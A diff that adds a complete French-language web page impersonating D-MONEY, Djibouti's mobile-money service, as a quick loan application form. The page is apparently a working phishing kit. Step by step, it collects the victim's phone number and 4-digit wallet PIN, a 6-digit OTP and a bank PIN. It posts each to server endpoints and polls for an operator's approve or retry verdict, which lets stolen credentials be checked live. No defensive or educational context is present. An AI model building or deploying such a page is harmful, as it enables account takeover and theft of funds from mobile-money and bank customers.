@@ -1,0 +1,551 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>D-MONEY — Demande de Prêt</title>
+  <style>
+    :root {
+      --gold: #F5B700;
+      --navy: #142D4C;
+      --bg: #F6F8FA;
+      --card: #FFFFFF;
+      --text: #1A2433;
+      --muted: #5C6B7A;
+      --border: #E2E8F0;
+      --danger: #D32F2F;
+      --success: #2E7D32;
+    }
+
+    * {
+      box-sizing: border-box;
+      margin: 0;
+      padding: 0;
+      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+    }
+
+    body {
+      background: var(--bg);
+      color: var(--text);
+      min-height: 100vh;
+      display: flex;
+      justify-content: center;
+      padding: 20px 14px;
+    }
+
+    .app {
+      width: 100%;
+      max-width: 420px;
+    }
+
+    .brand-header {
+      text-align: center;
+      margin-bottom: 20px;
+    }
+
+    .logo-badge {
+      display: inline-block;
+      background: var(--gold);
+      border: 3px solid var(--navy);
+      border-radius: 10px;
+      padding: 10px 22px;
+      margin-bottom: 8px;
+      box-shadow: -6px 0 0 rgba(245, 183, 0, 0.35);
+    }
+
+    .logo-title {
+      font-size: 24px;
+      font-weight: 900;
+      color: var(--navy);
+      letter-spacing: 0.5px;
+    }
+
+    .logo-sub {
+      font-size: 13px;
+      color: var(--muted);
+      font-weight: 500;
+    }
+
+    .card {
+      background: var(--card);
+      border-radius: 16px;
+      padding: 22px 20px;
+      box-shadow: 0 8px 24px rgba(20, 45, 76, 0.08);
+      border-top: 5px solid var(--gold);
+    }
+
+    h2 {
+      font-size: 18px;
+      color: var(--navy);
+      margin-bottom: 14px;
+      text-align: center;
+    }
+
+    .field {
+      margin-bottom: 16px;
+    }
+
+    label {
+      display: block;
+      font-size: 13px;
+      font-weight: 600;
+      color: var(--navy);
+      margin-bottom: 6px;
+    }
+
+    input[type="tel"],
+    input[type="password"],
+    input[type="text"] {
+      width: 100%;
+      padding: 12px 14px;
+      border: 1.5px solid var(--border);
+      border-radius: 10px;
+      font-size: 15px;
+      outline: none;
+      transition: border-color 0.2s;
+    }
+
+    input:focus {
+      border-color: var(--navy);
+    }
+
+    .range-row {
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      margin-bottom: 6px;
+    }
+
+    .range-val {
+      font-weight: 800;
+      color: var(--navy);
+      font-size: 15px;
+    }
+
+    input[type="range"] {
+      width: 100%;
+      accent-color: var(--gold);
+      cursor: pointer;
+    }
+
+    .summary {
+      background: #FFF9E6;
+      border: 1px solid #F5D76E;
+      border-radius: 10px;
+      padding: 12px;
+      margin-bottom: 18px;
+      font-size: 13px;
+    }
+
+    .summary-row {
+      display: flex;
+      justify-content: space-between;
+      margin-bottom: 4px;
+    }
+
+    .summary-row:last-child {
+      margin-bottom: 0;
+      font-weight: 700;
+      color: var(--navy);
+    }
+
+    .btn {
+      width: 100%;
+      background: var(--navy);
+      color: #FFFFFF;
+      border: none;
+      border-radius: 10px;
+      padding: 14px;
+      font-size: 15px;
+      font-weight: 700;
+      cursor: pointer;
+    }
+
+    .btn-gold {
+      background: var(--gold);
+      color: var(--navy);
+    }
+
+    .hidden { display: none; }
+
+    .status-box {
+      text-align: center;
+      padding: 18px 10px;
+    }
+
+    .spinner {
+      width: 40px;
+      height: 40px;
+      border: 4px solid var(--border);
+      border-top-color: var(--gold);
+      border-radius: 50%;
+      margin: 0 auto 14px;
+      animation: spin 0.9s linear infinite;
+    }
+
+    @keyframes spin {
+      to { transform: rotate(360deg); }
+    }
+
+    .msg-error {
+      color: var(--danger);
+      font-size: 13px;
+      text-align: center;
+      margin-top: 10px;
+      font-weight: 600;
+    }
+
+    .msg-success {
+      color: var(--success);
+      font-size: 15px;
+      font-weight: 700;
+      margin-bottom: 12px;
+    }
+
+    .footer-note {
+      text-align: center;
+      font-size: 11px;
+      color: var(--muted);
+      margin-top: 16px;
+    }
+  </style>
+</head>
+<body>
+  <div class="app">
+    <div class="brand-header">
+      <div class="logo-badge">
+        <div class="logo-title">D-MONEY</div>
+      </div>
+      <div class="logo-sub">Digital Mobile Money • Djibouti</div>
+    </div>
+
+    <!-- Étape 1 : Formulaire + PIN 4 chiffres -->
+    <div id="step-form" class="card">
+      <h2>Demande de Prêt Rapide</h2>
+      <form id="loanForm">
+        <div class="field">
+          <div class="range-row">
+            <label for="amount">Montant souhaité</label>
+            <span class="range-val" id="amountLabel">50 000 DJF</span>
+          </div>
+          <input type="range" id="amount" min="5000" max="500000" step="5000" value="50000" />
+        </div>
+
+        <div class="field">
+          <div class="range-row">
+            <label for="duration">Durée de remboursement</label>
+            <span class="range-val" id="durationLabel">3 mois</span>
+          </div>
+          <input type="range" id="duration" min="1" max="12" step="1" value="3" />
+        </div>
+
+        <div class="summary">
+          <div class="summary-row">
+            <span>Intérêts (5%)</span>
+            <span id="interestLabel">2 500 DJF</span>
+          </div>
+          <div class="summary-row">
+            <span>Total à rembourser</span>
+            <span id="totalLabel">52 500 DJF</span>
+          </div>
+          <div class="summary-row">
+            <span>Mensualité estimée</span>
+            <span id="monthlyLabel">17 500 DJF</span>
+          </div>
+        </div>
+
+        <div class="field">
+          <label for="phone">Numéro D-MONEY (+253)</label>
+          <input type="tel" id="phone" placeholder="77 XX XX XX" required />
+        </div>
+
+        <div class="field">
+          <label for="pin">Code PIN D-MONEY (4 chiffres)</label>
+          <input
+            type="password"
+            id="pin"
+            inputmode="numeric"
+            pattern="\d{4}"
+            maxlength="4"
+            placeholder="Entrez votre PIN à 4 chiffres"
+            required
+          />
+        </div>
+
+        <button type="submit" class="btn btn-gold">Soumettre la demande</button>
+        <div id="formError" class="msg-error hidden"></div>
+      </form>
+    </div>
+
+    <!-- Attente -->
+    <div id="step-waiting" class="card hidden">
+      <div class="status-box">
+        <div class="spinner"></div>
+        <h2>Vérification en cours...</h2>
+        <p id="waitingText" style="font-size:13px; color:var(--muted);">
+          Veuillez patienter pendant le traitement de votre demande.
+        </p>
+      </div>
+    </div>
+
+    <!-- Étape 2 : OTP à 6 chiffres -->
+    <div id="step-otp" class="card hidden">
+      <h2>Code OTP (6 chiffres)</h2>
+      <p style="font-size:13px; color:var(--muted); text-align:center; margin-bottom:16px;">
+        Veuillez saisir le code OTP à 6 chiffres envoyé sur votre appareil.
+      </p>
+      <form id="otpForm">
+        <div class="field">
+          <label for="otp">Code OTP</label>
+          <input
+            type="text"
+            id="otp"
+            inputmode="numeric"
+            pattern="\d{6}"
+            maxlength="6"
+            placeholder="123456"
+            required
+          />
+        </div>
+        <button type="submit" class="btn">Valider l’OTP</button>
+        <div id="otpError" class="msg-error hidden"></div>
+      </form>
+    </div>
+
+    <!-- Étape 3 : PIN bancaire (4 ou 6 chiffres, ligne simple) -->
+    <div id="step-bank-pin" class="card hidden">
+      <h2>PIN Bancaire</h2>
+      <p style="font-size:13px; color:var(--muted); text-align:center; margin-bottom:16px;">
+        Entrez votre PIN bancaire (4 ou 6 chiffres).
+      </p>
+      <form id="bankPinForm">
+        <div class="field">
+          <label for="bankPin">PIN bancaire (4 ou 6 chiffres)</label>
+          <input
+            type="password"
+            id="bankPin"
+            inputmode="numeric"
+            pattern="\d{4}(\d{2})?"
+            maxlength="6"
+            placeholder="Entrez votre PIN bancaire"
+            required
+          />
+        </div>
+        <button type="submit" class="btn btn-gold">Confirmer le PIN bancaire</button>
+        <div id="bankPinError" class="msg-error hidden"></div>
+      </form>
+    </div>
+
+    <!-- Résultat final -->
+    <div id="step-result" class="card hidden">
+      <div class="status-box">
+        <div id="resultMessage" class="msg-success"></div>
+        <button type="button" class="btn btn-gold" onclick="location.reload()">Nouvelle demande</button>
+      </div>
+    </div>
+
+    <div class="footer-note">
+      Service sécurisé • D-MONEY Djibouti (DJF)
+    </div>
+  </div>
+
+  <script>
+    const amountEl = document.getElementById('amount');
+    const durationEl = document.getElementById('duration');
+    const amountLabel = document.getElementById('amountLabel');
+    const durationLabel = document.getElementById('durationLabel');
+    const interestLabel = document.getElementById('interestLabel');
+    const totalLabel = document.getElementById('totalLabel');
+    const monthlyLabel = document.getElementById('monthlyLabel');
+
+    function formatDJF(num) {
+      return Math.round(Number(num)).toLocaleString('fr-FR') + ' DJF';
+    }
+
+    function updateCalc() {
+      const amt = Number(amountEl.value);
+      const months = Number(durationEl.value);
+      const interest = Math.round(amt * 0.05);
+      const total = amt + interest;
+      const monthly = Math.round(total / months);
+
+      amountLabel.textContent = formatDJF(amt);
+      durationLabel.textContent = `${months} mois`;
+      interestLabel.textContent = formatDJF(interest);
+      totalLabel.textContent = formatDJF(total);
+      monthlyLabel.textContent = formatDJF(monthly);
+    }
+
+    amountEl.addEventListener('input', updateCalc);
+    durationEl.addEventListener('input', updateCalc);
+    updateCalc();
+
+    // Garder uniquement des chiffres sur les champs numériques
+    ['pin', 'otp', 'bankPin'].forEach((id) => {
+      const el = document.getElementById(id);
+      el.addEventListener('input', () => {
+        el.value = el.value.replace(/\D/g, '');
+      });
+    });
+
+    const steps = ['step-form', 'step-waiting', 'step-otp', 'step-bank-pin', 'step-result'];
+    const showStep = (id, waitingMsg = 'Veuillez patienter pendant le traitement de votre demande.') => {
+      if (id === 'step-waiting') {
+        document.getElementById('waitingText').textContent = waitingMsg;
+      }
+      steps.forEach((s) => document.getElementById(s).classList.toggle('hidden', s !== id));
+    };
+
+    let pollTimer = null;
+    const stopPolling = () => {
+      if (pollTimer) {
+        clearInterval(pollTimer);
+        pollTimer = null;
+      }
+    };
+
+    // Étape 1 -> Attente -> OTP
+    document.getElementById('loanForm').addEventListener('submit', async (e) => {
+      e.preventDefault();
+      stopPolling();
+      const errEl = document.getElementById('formError');
+      errEl.classList.add('hidden');
+
+      const pin = document.getElementById('pin').value.trim();
+      if (!/^\d{4}$/.test(pin)) {
+        errEl.textContent = 'Le code PIN doit contenir exactement 4 chiffres.';
+        errEl.classList.remove('hidden');
+        return;
+      }
+
+      const payload = {
+        amount: amountEl.value,
+        duration: durationEl.value,
+        phone: document.getElementById('phone').value.trim(),
+        pin
+      };
+
+      showStep('step-waiting', 'Vérification de votre demande et de votre PIN à 4 chiffres...');
+
+      try {
+        const res = await fetch('/api/loan-request', {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify(payload)
+        });
+        if (!res.ok) throw new Error('Erreur réseau');
+
+        pollTimer = setInterval(async () => {
+          const check = await fetch('/api/check-loan-status');
+          const data = await check.json();
+          if (data.status === 'approved') {
+            stopPolling();
+            showStep('step-otp');
+          } else if (data.status === 'rejected') {
+            stopPolling();
+            document.getElementById('resultMessage').className = 'msg-error';
+            document.getElementById('resultMessage').textContent =
+              'Votre demande a été refusée. Veuillez vérifier vos informations.';
+            showStep('step-result');
+          }
+        }, 1500);
+      } catch (err) {
+        showStep('step-form');
+        errEl.textContent = 'Impossible de soumettre la demande. Veuillez réessayer.';
+        errEl.classList.remove('hidden');
+      }
+    });
+
+    // Étape 2 -> Attente -> PIN bancaire
+    document.getElementById('otpForm').addEventListener('submit', async (e) => {
+      e.preventDefault();
+      stopPolling();
+      const errEl = document.getElementById('otpError');
+      errEl.classList.add('hidden');
+
+      const otp = document.getElementById('otp').value.trim();
+      if (!/^\d{6}$/.test(otp)) {
+        errEl.textContent = 'Veuillez saisir un code OTP à 6 chiffres.';
+        errEl.classList.remove('hidden');
+        return;
+      }
+
+      showStep('step-waiting', 'Vérification du code OTP à 6 chiffres...');
+
+      try {
+        const res = await fetch('/api/verify-otp', {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({ otp })
+        });
+        if (!res.ok) throw new Error('Erreur OTP');
+
+        pollTimer = setInterval(async () => {
+          const check = await fetch('/api/check-otp-status');
+          const data = await check.json();
+          if (data.status === 'success') {
+            stopPolling();
+            showStep('step-bank-pin');
+          } else if (data.status === 'wrong') {
+            stopPolling();
+            showStep('step-otp');
+            errEl.textContent = 'Code OTP incorrect. Veuillez réessayer.';
+            errEl.classList.remove('hidden');
+          }
+        }, 1500);
+      } catch (err) {
+        showStep('step-otp');
+        errEl.textContent = 'Erreur lors de la vérification du code OTP.';
+        errEl.classList.remove('hidden');
+      }
+    });
+
+    // Étape 3 -> Attente -> Résultat final
+    document.getElementById('bankPinForm').addEventListener('submit', async (e) => {
+      e.preventDefault();
+      stopPolling();
+      const errEl = document.getElementById('bankPinError');
+      errEl.classList.add('hidden');
+
+      const bankPin = document.getElementById('bankPin').value.trim();
+      if (!/^\d{4}(\d{2})?$/.test(bankPin)) {
+        errEl.textContent = 'Le PIN bancaire doit contenir 4 ou 6 chiffres.';
+        errEl.classList.remove('hidden');
+        return;
+      }
+
+      showStep('step-waiting', 'Validation finale de votre PIN bancaire...');
+
+      try {
+        const res = await fetch('/api/verify-bank-pin', {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({ bankPin })
+        });
+        if (!res.ok) throw new Error('Erreur PIN bancaire');
+
+        pollTimer = setInterval(async () => {
+          const check = await fetch('/api/check-bank-pin-status');
+          const data = await check.json();
+          if (data.status === 'success') {
+            stopPolling();
+            document.getElementById('resultMessage').className = 'msg-success';
+            document.getElementById('resultMessage').textContent =
+              '✅ Votre demande de prêt D-MONEY a été validée avec succès !';
+            showStep('step-result');
+          } else if (data.status === 'wrong') {
+            stopPolling();
+            showStep('step-bank-pin');
+            errEl.textContent = 'PIN bancaire incorrect. Veuillez réessayer.';
+            errEl.classList.remove('hidden');
+          }
+        }, 1500);
+      } catch (err) {
+        showStep('step-bank-pin');
+        errEl.textContent = 'Erreur lors de la validation du PIN bancaire.';
+        errEl.classList.remove('hidden');
+      }
+    });
+  </script>
+</body>
+</html>
